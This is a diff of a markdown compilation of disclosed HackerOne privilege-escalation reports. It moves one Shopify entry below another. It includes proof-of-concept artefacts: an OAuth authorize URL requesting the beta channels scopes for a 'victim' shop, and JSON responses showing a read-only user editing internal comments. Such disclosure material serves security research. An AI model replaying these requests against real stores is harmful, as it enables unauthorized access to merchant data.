@@ -518,13 +518,6 @@ Source: `hackerone/reports/2020/860348.md` (https://hackerone.com/reports/860348
 {"data":{"shop":{"currencyCode":"INR","ianaTimezone":"America\/New_York","countryCode":"IN","features":{"retailPackage":true,"__typename":"ShopFeatures"},"staffPermissionsBetaFlag":false,"accountSetupQuestionsAnswers":[{"answer":"No locations yet","handle":"number_locations","__typename":"AccountSetupQuestionsAnswer"},{"answer":"1","handle":"offline_brick_and_mortar","__typename":"AccountSetupQuestionsAnswer"},{"answer":"1","handle":"offline_markets_fairs","__typename":"AccountSetupQuestionsAnswer"},{"answer":"1","handle":"offline_temp_shops","__typename":"AccountSetupQuestionsAnswer"}],"plan":{"trial":false,"__typename":"ShopPlan"},"accountOwner":{"email":"kunal94@wearehackerone.com","__typename":"StaffMember"},"__typename":"Shop"},"locations":{"edges":[{"node":{"name":"khudirampally, bagdogra","id":"gid:\/\/shopify\/Location\/35202859030","addressVerified":false,"hasActiveInventory":true,"__typename":"Location"},"__typename":"LocationEdge"},{"node":{"name":"test","id":"gid:\/\/shopify\/Location\/35202891798","addressVerified":true,"hasActiveInventory":true,"__typename":"Location"},"__typename":"LocationEdge"}],"__typename":"LocationConnection"},"products":{"edges":[{"node":{"id":"gid:\/\/shopify\/Product\/4351723438102","__typename":"Product"},"__typename":"ProductEdge"}],"__typename":"ProductConnection"}},"extensions":{"cost":{"requestedQueryCost":60,"actualQueryCost":12,"throttleStatus":{"maximumAvailable":600000.0,"currentlyAvailable":599988,"restoreRate":30000.0}}}}
 ```
 
-## #98499 Apps can access 'channels' beta api — shopify — $500 — Privilege Escalation
-Source: `hackerone/reports/2015/98499.md` (https://hackerone.com/reports/98499)
-
-```
-    https://victim.myshopify.com/admin/oauth/authorize?client_id=fc49e813f5aad9c8d8f65117031a9684&scope=read_apps,write_apps,write_content,read_content,write_customers,read_customers,read_disputes,write_fulfillments,read_fulfillments,write_gift_cards,read_gift_cards,write_orders,read_orders,read_products,write_products,read_script_tags,write_script_tags,write_scripts,read_scripts,read_shipping,write_shipping,write_social_network_accounts,read_social_network_accounts,read_themes,write_themes,read_channels,write_channels&redirect_uri=http://while42.myshopify.com/&state=123&shop=while42
-```
-
 ## #119221 User with Read-Only permissions can edit the Internal comment Activities on Bug Reports After Revoke the team access permissions — security — $500 — Privilege Escalation
 Source: `hackerone/reports/2016/119221.md` (https://hackerone.com/reports/119221)
 
@@ -538,6 +531,13 @@ Origin: https://hackerone.com
 <redacted>
 
 {"id":815794,"is_internal":true,"editable":true,"type":"Activities::Comment","message":"bugtested","markdown_message":"<p>bugtested</p>\n","automated_response":false,"created_at":"2016-02-28T02:51:41.488Z","updated_at":"2016-02-28T02:51:41.488Z","actor":{"username":"Bob","url":"https://hackerone.com/Bob","profile_picture_urls":{"medium":"/assets/avatars/default-9e818ea07a7aa609d7d6dfa75612832e.png"}}}
+```
+
+## #98499 Apps can access 'channels' beta api — shopify — $500 — Privilege Escalation
+Source: `hackerone/reports/2015/98499.md` (https://hackerone.com/reports/98499)
+
+```
+    https://victim.myshopify.com/admin/oauth/authorize?client_id=fc49e813f5aad9c8d8f65117031a9684&scope=read_apps,write_apps,write_content,read_content,write_customers,read_customers,read_disputes,write_fulfillments,read_fulfillments,write_gift_cards,read_gift_cards,write_orders,read_orders,read_products,write_products,read_script_tags,write_script_tags,write_scripts,read_scripts,read_shipping,write_shipping,write_social_network_accounts,read_social_network_accounts,read_themes,write_themes,read_channels,write_channels&redirect_uri=http://while42.myshopify.com/&state=123&shop=while42
 ```
 
 ## #300099 [www.zomato.com] Privilege Escalation - Control reviews - /████dashboard_handler.php — eternal — $300 — Privilege Escalation
